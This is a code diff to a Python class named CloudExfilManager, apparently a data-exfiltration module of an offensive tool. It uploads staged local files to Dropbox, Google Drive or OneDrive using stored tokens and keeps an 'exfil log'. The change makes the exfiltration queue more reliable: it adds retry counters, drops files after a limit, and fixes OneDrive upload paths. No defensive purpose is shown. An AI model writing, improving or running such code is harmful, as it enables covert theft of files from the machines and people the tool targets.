@@ -139,27 +139,66 @@ class CloudExfilManager:
     def flush_queue(self) -> dict[str, Any]:
         """Retry every queued file against the configured provider.
 
+        Each staged file carries an attempt counter in its name
+        (``<ts>_<n>_<name>``). A failed flush increments the counter;
+        past ``QUEUE_RETRY_LIMIT`` the file is dropped (the audit log
+        already carries the outcome) so the queue never duplicates or
+        grows unboundedly. Direct ``_dispatch`` on the staged copy: the
+        re-queue path is bypassed, so a retry never enqueues a new copy.
+
         Returns:
-            Summary dict with ``retried``, ``uploaded``, ``kept`` counts.
+            Summary dict with ``retried``, ``uploaded``, ``kept``, ``dropped`` counts.
         """
-        summary = {"retried": 0, "uploaded": 0, "kept": 0}
+        summary = {"retried": 0, "uploaded": 0, "kept": 0, "dropped": 0}
         queue_dir = Path(self.config.queue_dir)
         if not queue_dir.is_dir():
             return summary
+        token = self.config.tokens.get(self.config.provider, "")
         for staged in sorted(queue_dir.iterdir()):
             if not staged.is_file():
                 continue
             summary["retried"] += 1
-            outcome = self.upload(str(staged))
-            if outcome.get("status") == "uploaded":
+            try:
+                uploaded = bool(token) and self._dispatch(staged, token)
+            except Exception as exc:
+                log.debug(f"queue retry failed for {staged}: {exc}")
+                uploaded = False
+            if uploaded:
                 summary["uploaded"] += 1
                 try:
                     staged.unlink()
                 except OSError as exc:
                     log.debug(f"queue cleanup failed for {staged}: {exc}")
-            else:
-                summary["kept"] += 1
+                continue
+            attempts = _staged_attempts(staged.name)
+            if attempts + 1 >= QUEUE_RETRY_LIMIT:
+                summary["dropped"] += 1
+                try:
+                    staged.unlink()
+                except OSError as exc:
+                    log.debug(f"queue drop failed for {staged}: {exc}")
+                    summary["dropped"] -= 1
+                    summary["kept"] += 1
+                continue
+            summary["kept"] += 1
+            self._bump_attempts(staged, attempts)
         return summary
+
+    def _bump_attempts(self, staged: Path, attempts: int) -> None:
+        """Rewrite the staged filename with an incremented attempt counter.
+
+        Args:
+            staged: Current staged file path.
+            attempts: Current attempt count embedded in the name.
+        """
+        parts = staged.name.split("_", 2)
+        if len(parts) < 3:
+            return
+        new_name = f"{parts[0]}_{attempts + 1}_{parts[2]}"
+        try:
+            staged.rename(staged.parent / new_name)
+        except OSError as exc:
+            log.debug(f"attempt bump failed for {staged}: {exc}")
 
     def _dispatch(self, source: Path, token: str) -> bool:
         """Perform the provider upload and return True on success.
@@ -182,9 +221,7 @@ class CloudExfilManager:
         if self.config.provider == "dropbox":
             headers["Dropbox-API-Arg"] = json.dumps({"path": f"/{name}", "mode": "add"})
             headers["Content-Type"] = "application/octet-stream"
-            response = requests.post(
-                DROPBOX_UPLOAD_URL, headers=headers, data=data, timeout=self.config.timeout_s
-            )
+            response = requests.post(DROPBOX_UPLOAD_URL, headers=headers, data=data, timeout=self.config.timeout_s)
         elif self.config.provider == "gdrive":
             headers["Content-Type"] = "application/octet-stream"
             response = requests.post(
@@ -196,7 +233,9 @@ class CloudExfilManager:
             )
         else:
             headers["Content-Type"] = "application/octet-stream"
-            url = f"{ONEDRIVE_UPLOAD_URL}:{name}:/content"
+            from urllib.parse import quote
+
+            url = f"{ONEDRIVE_UPLOAD_URL}:/{quote(name)}:/content"
             response = requests.put(url, headers=headers, data=data, timeout=self.config.timeout_s)
         return 200 <= response.status_code < 300
 
@@ -212,7 +251,7 @@ class CloudExfilManager:
         try:
             queue_dir = Path(self.config.queue_dir)
             queue_dir.mkdir(parents=True, exist_ok=True)
-            staged = queue_dir / f"{int(time.time())}_{Path(file_path).name}"
+            staged = queue_dir / f"{int(time.time())}_0_{Path(file_path).name}"
             shutil.copy2(file_path, staged)
             return str(staged)
         except Exception as exc:
@@ -237,6 +276,24 @@ class CloudExfilManager:
         except Exception as exc:
             log.debug(f"exfil log append failed: {exc}")
         return outcome
+
+
+def _staged_attempts(name: str) -> int:
+    """Return the attempt counter embedded in a staged filename.
+
+    Args:
+        name: Staged filename (``<ts>_<n>_<name>``).
+
+    Returns:
+        The attempt count; 0 when the name has no counter.
+    """
+    parts = name.split("_", 2)
+    if len(parts) < 3:
+        return 0
+    try:
+        return int(parts[1])
+    except ValueError:
+        return 0
 
 
 __all__ = [
